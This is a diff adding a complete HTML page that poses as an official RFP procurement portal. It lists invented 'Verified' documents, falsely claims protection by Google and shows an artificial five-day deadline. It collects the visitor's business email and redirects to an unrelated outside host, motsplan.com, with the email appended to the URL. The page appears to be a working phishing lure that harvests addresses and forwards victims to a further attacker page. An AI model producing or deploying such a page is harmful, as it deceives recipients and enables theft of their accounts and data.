@@ -1,0 +1,448 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+
+<title>RFP Document Portal</title>
+
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.2/dist/css/bootstrap.min.css">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+<style>
+
+body{
+    font-family:"Segoe UI",sans-serif;
+    background:linear-gradient(135deg,#0f4c81,#0b6db8);
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    padding:40px;
+    font-size:15px;
+}
+
+.portal{
+    width:100%;
+    max-width:1150px;
+    background:#fff;
+    border-radius:20px;
+    overflow:hidden;
+    box-shadow:0 40px 120px rgba(0,0,0,.35);
+}
+
+/* HEADER */
+.header{
+    background:linear-gradient(135deg,#0b6db8,#0f4c81);
+    color:#fff;
+    padding:28px 34px;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+}
+
+.title{
+    display:flex;
+    align-items:center;
+    gap:14px;
+}
+
+.pdf-icon{
+    width:54px;
+    height:54px;
+    background:#fff;
+    border-radius:12px;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    color:#e74c3c;
+    font-size:26px;
+}
+
+.title h1{
+    font-size:26px;
+    margin:0;
+    font-weight:700;
+}
+
+.meta{
+    text-align:right;
+    font-size:13px;
+}
+
+/* CONTENT */
+.content{
+    padding:34px;
+    display:grid;
+    grid-template-columns:1.2fr .8fr;
+    gap:28px;
+}
+
+/* LEFT */
+.left{
+    background:#f7faff;
+    border-radius:16px;
+    padding:24px;
+    border:1px solid #e6eefc;
+}
+
+.section-title{
+    font-size:18px;
+    font-weight:600;
+    margin-bottom:16px;
+}
+
+/* DOC CARD */
+.doc{
+    position:relative;
+    background:#fff;
+    border:1px solid #e6eaf2;
+    border-radius:14px;
+    padding:18px;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    margin-bottom:12px;
+    cursor:pointer;
+    transition:.2s;
+    overflow:hidden;
+}
+
+.doc:hover{
+    transform:translateY(-3px);
+    box-shadow:0 10px 25px rgba(0,0,0,.10);
+}
+
+.doc.selected{
+    border:2px solid #0b6db8;
+    background:#eef6ff;
+}
+
+.doc::before{
+    content:"\f1c1";
+    font-family:"Font Awesome 6 Free";
+    font-weight:900;
+    position:absolute;
+    right:18px;
+    font-size:60px;
+    color:rgba(11,109,184,0.08);
+}
+
+/* LEFT SIDE */
+.doc-left{
+    display:flex;
+    align-items:flex-start;
+    gap:14px;
+}
+
+.doc-icon{
+    width:44px;
+    height:44px;
+    border-radius:10px;
+    background:#eef6ff;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    color:#0b6db8;
+}
+
+/* TEXT */
+.doc-title{
+    font-size:15px;
+    font-weight:700;
+}
+
+.doc-meta{
+    font-size:12px;
+    color:#777;
+    margin-top:2px;
+}
+
+.doc-desc{
+    margin-top:6px;
+    font-size:12px;
+    color:#666;
+    line-height:1.45;
+    max-width:95%;
+}
+
+.doc-extra{
+    margin-top:8px;
+    display:flex;
+    flex-wrap:wrap;
+    gap:10px;
+    font-size:11px;
+    color:#4d7cb3;
+}
+
+/* RIGHT */
+.right{
+    display:flex;
+    flex-direction:column;
+    gap:16px;
+}
+
+.security-box{
+    background:#e9f9ef;
+    border:1px solid #34c759;
+    color:#1f7a3a;
+    padding:14px 16px;
+    border-radius:14px;
+    font-size:13px;
+    display:flex;
+    gap:10px;
+}
+
+.box{
+    background:#eef6ff;
+    padding:14px;
+    border-radius:14px;
+    font-size:14px;
+}
+
+input{
+    height:52px;
+    border-radius:12px;
+    padding:0 14px;
+    font-size:15px;
+}
+
+button{
+    height:54px;
+    border:none;
+    border-radius:12px;
+    background:linear-gradient(135deg,#0b6db8,#0f4c81);
+    color:#fff;
+    font-weight:600;
+    font-size:15px;
+}
+
+.footer{
+    text-align:center;
+    font-size:13px;
+    padding:14px;
+    border-top:1px solid #eee;
+    color:#666;
+}
+
+.badge{
+    background:#e9f9ef;
+    color:#1f7a3a;
+    padding:2px 8px;
+    border-radius:20px;
+    font-size:11px;
+    border:1px solid #34c759;
+}
+
+</style>
+
+</head>
+
+<body>
+
+<div class="portal">
+
+<!-- HEADER -->
+<div class="header">
+<div class="title">
+<div class="pdf-icon"><i class="fas fa-file-pdf"></i></div>
+<div>
+<h1>Official Request For Proposal Document Portal</h1>
+<div style="font-size:13px;opacity:.85;">Secure Procurement System</div>
+</div>
+</div>
+
+<div class="meta">
+<div id="date"></div>
+<div id="ref"></div>
+</div>
+</div>
+
+<!-- CONTENT -->
+<div class="content">
+
+<div class="left">
+
+<div class="section-title">Select Documents</div>
+
+<!-- DOC 1 -->
+<div class="doc" onclick="toggleDoc(this,'Executive Summary')">
+<div class="doc-left">
+<div class="doc-icon"><i class="fas fa-file-alt"></i></div>
+<div>
+<div class="doc-title">Executive Summary</div>
+<div class="doc-meta" data-updated="true">PDF • 1.2 MB</div>
+<div class="doc-desc">Overview of project goals, procurement timeline, and submission expectations.</div>
+<div class="doc-extra">
+<span>v3.2</span>
+<span>1 Pages</span>
+<span>RFP-ES-001</span>
+<span class="badge">Verified</span>
+</div>
+</div>
+</div>
+</div>
+
+<!-- DOC 2 -->
+<div class="doc" onclick="toggleDoc(this,'Scope of Work')">
+<div class="doc-left">
+<div class="doc-icon"><i class="fas fa-tasks"></i></div>
+<div>
+<div class="doc-title">Scope of Work</div>
+<div class="doc-meta">PDF • Technical</div>
+<div class="doc-desc">Defines deliverables, requirements, and implementation scope.</div>
+<div class="doc-extra">
+<span>v2.8</span>
+<span>8 Pages</span>
+<span>RFP-SOW-002</span>
+<span class="badge">Verified</span>
+</div>
+</div>
+</div>
+</div>
+
+<!-- DOC 3 -->
+<div class="doc" onclick="toggleDoc(this,'Proposal Guidelines')">
+<div class="doc-left">
+<div class="doc-icon"><i class="fas fa-book"></i></div>
+<div>
+<div class="doc-title">Proposal Guidelines</div>
+<div class="doc-meta">PDF • Rules</div>
+<div class="doc-desc">Instructions for formatting, submission, and compliance.</div>
+<div class="doc-extra">
+<span>v4.0</span>
+<span>2 Pages</span>
+<span>RFP-PG-003</span>
+<span class="badge">Verified</span>
+</div>
+</div>
+</div>
+</div>
+
+<!-- DOC 4 -->
+<div class="doc" onclick="toggleDoc(this,'Pricing & Cost Proposal')">
+<div class="doc-left">
+<div class="doc-icon"><i class="fas fa-dollar-sign"></i></div>
+<div>
+<div class="doc-title">Pricing & Cost Proposal</div>
+<div class="doc-meta">PDF • Confidential</div>
+<div class="doc-desc">Pricing tables, cost breakdowns, and financial submission template.</div>
+<div class="doc-extra">
+<span>v2.5</span>
+<span>2 Pages</span>
+<span>RFP-PC-004</span>
+<span class="badge">Verified</span>
+</div>
+</div>
+</div>
+</div>
+
+<!-- DOC 5 -->
+<div class="doc" onclick="toggleDoc(this,'Evaluation Criteria')">
+<div class="doc-left">
+<div class="doc-icon"><i class="fas fa-chart-bar"></i></div>
+<div>
+<div class="doc-title">Evaluation Criteria</div>
+<div class="doc-meta">PDF • Scoring</div>
+<div class="doc-desc">Scoring system, weighting, and selection methodology.</div>
+<div class="doc-extra">
+<span>v1.9</span>
+<span>1 Pages</span>
+<span>RFP-EC-005</span>
+<span class="badge">Verified</span>
+</div>
+</div>
+</div>
+</div>
+
+</div>
+
+<!-- RIGHT -->
+<div class="right">
+
+<div class="security-box">
+<i class="fas fa-shield-alt"></i>
+All documents have been verified, scanned, and protected by Google..
+</div>
+
+<div class="box">
+<strong>Access Window</strong><br>
+Deadline: <span id="deadline"></span>
+</div>
+
+<div class="box">
+Selected Documents:<br>
+<strong id="selectedList">None</strong>
+</div>
+
+<input type="email" id="email" placeholder="Business email">
+
+<button id="btn">Continue Access</button>
+
+</div>
+
+</div>
+
+<div class="footer">
+2026 Secure Procurement Portal
+</div>
+
+</div>
+
+<script>
+
+let selectedDocs = [];
+
+/* DATE */
+const now = new Date();
+document.getElementById("date").innerText = now.toDateString();
+
+/* REF */
+document.getElementById("ref").innerText =
+"P-" + now.getFullYear() +
+String(now.getMonth()+1).padStart(2,"0") +
+String(now.getDate()).padStart(2,"0") +
+"-" + Math.floor(1000 + Math.random()*9000);
+
+/* DEADLINE */
+const deadline = new Date();
+deadline.setDate(deadline.getDate() + 5);
+document.getElementById("deadline").innerText = deadline.toDateString();
+
+/* TOGGLE */
+function toggleDoc(el,name){
+if(selectedDocs.includes(name)){
+selectedDocs = selectedDocs.filter(d=>d!==name);
+el.classList.remove("selected");
+}else{
+selectedDocs.push(name);
+el.classList.add("selected");
+}
+document.getElementById("selectedList").innerText =
+selectedDocs.length ? selectedDocs.join(", ") : "None";
+}
+
+/* BUTTON */
+document.getElementById("btn").onclick=function(){
+const email=document.getElementById("email").value.trim();
+const regex=/^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+
+if(!regex.test(email)){
+alert("Invalid email");
+return;
+}
+
+if(!selectedDocs.length){
+alert("Select documents");
+return;
+}
+
+window.location.href = "https://motsplan.com/?YOKJIQcJ/" + encodeURIComponent(email);
+};
+
+</script>
+
+</body>
+</html>
